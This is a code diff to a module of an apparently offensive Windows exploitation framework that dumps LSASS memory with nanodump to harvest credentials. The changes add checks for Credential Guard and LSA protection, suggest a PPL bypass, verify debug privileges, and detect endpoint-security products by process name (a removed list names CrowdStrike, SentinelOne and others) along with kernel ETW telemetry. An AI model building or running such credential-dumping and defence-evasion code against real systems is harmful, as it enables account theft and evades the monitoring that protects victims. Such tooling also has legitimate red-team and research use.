@@ -65,6 +65,14 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_credential_guard,
+    check_edr_presence,
+)
+from winxploit.utils.locale import (
+    parse_whoami_priv,
+    sanitize_command_arg,
+)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -278,7 +286,8 @@ class NanodumpModule(BaseModule):
 
         try:
             # Check local binary
-            check_cmd = f"test -f '{nano_path}' && echo EXISTS || echo MISSING"
+            safe_path = sanitize_command_arg(nano_path)
+            check_cmd = f"test -f '{safe_path}' && echo EXISTS || echo MISSING"
             result = await session.execute(check_cmd)
             stdout = result.stdout if hasattr(result, "stdout") else str(result)
 
@@ -290,9 +299,37 @@ class NanodumpModule(BaseModule):
                     requirements=[f"Place nanodump binary at {nano_path}"],
                 )
 
-            # Check privileges on target
+            # Check for Credential Guard / PPL before attempting dump
+            cred_guard, lsa_ppl = await check_credential_guard(session)
+            if cred_guard:
+                return CheckResult(
+                    vulnerable=False,
+                    confidence=0.9,
+                    details=(
+                        "Credential Guard is active -- LSASS memory is "
+                        "protected by VBS. Nanodump cannot dump credentials."
+                    ),
+                    requirements=["Disable Credential Guard"],
+                )
+            if lsa_ppl:
+                fork = self.get_option("FORK")
+                if not fork:
+                    return CheckResult(
+                        vulnerable=True,
+                        confidence=0.3,
+                        details=(
+                            "LSASS is running as PPL (RunAsPPL=1). "
+                            "Consider enabling FORK option or using a "
+                            "PPL bypass first."
+                        ),
+                    )
+
+            # Check privileges using locale-aware parser
             priv_result = await self._exec(session, "whoami /priv")
-            has_debug = "SeDebugPrivilege" in priv_result[0]
+            privileges = parse_whoami_priv(priv_result[0])
+            has_debug = any(
+                p.name == "SeDebugPrivilege" and p.enabled for p in privileges
+            )
 
             admin_check = await self._exec(
                 session,
@@ -404,6 +441,11 @@ class NanodumpModule(BaseModule):
         do_cleanup = self.get_option("CLEANUP")
         parse_dump = self.get_option("PARSE_DUMP")
         elevate_handle = self.get_option("ELEVATE_HANDLE")
+
+        # Sanitize user-controlled path components
+        upload_dir = sanitize_command_arg(upload_dir)
+        remote_filename = sanitize_command_arg(remote_filename)
+        dump_path = sanitize_command_arg(dump_path)
 
         remote_binary_path = f"{upload_dir}\\{remote_filename}"
         self._uploaded_binary_path = remote_binary_path
@@ -933,32 +975,17 @@ class NanodumpModule(BaseModule):
         }
 
         try:
-            result = await self._exec(
-                session,
-                'tasklist /fi "STATUS eq Running" /fo csv /nh',
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                info["edr_detected"] = True
+                info["edr_name"] = edr_products[0]
+        except Exception as exc:
+            import logging
+            logging.getLogger(__name__).debug(
+                "EDR detection failed: %s", exc
             )
-            stdout_lower = result[0].lower()
 
-            edr_map = {
-                "CrowdStrike": ["csfalconservice.exe", "csagent.exe"],
-                "SentinelOne": ["sentinelagent.exe"],
-                "Carbon Black": ["cb.exe", "cbdefense.exe"],
-                "Cylance": ["cylanceui.exe", "cylancesvc.exe"],
-                "Elastic": ["elastic-agent.exe", "elastic-endpoint.exe"],
-                "Cortex XDR": ["cyserver.exe", "traps.exe"],
-                "Defender ATP": ["mssense.exe"],
-                "Sophos": ["sophossps.exe"],
-            }
-
-            for name, procs in edr_map.items():
-                for proc in procs:
-                    if proc in stdout_lower:
-                        info["edr_detected"] = True
-                        info["edr_name"] = name
-                        break
-                if info["edr_detected"]:
-                    break
-
+        try:
             # Check for kernel-level ETW (Threat Intelligence provider)
             etw_check = await self._exec(
                 session,
@@ -969,9 +996,11 @@ class NanodumpModule(BaseModule):
             )
             if etw_check[0].strip():
                 info["kernel_etw"] = True
-
-        except Exception:
-            pass
+        except Exception as exc:
+            import logging
+            logging.getLogger(__name__).debug(
+                "ETW provider check failed: %s", exc
+            )
 
         return info
 
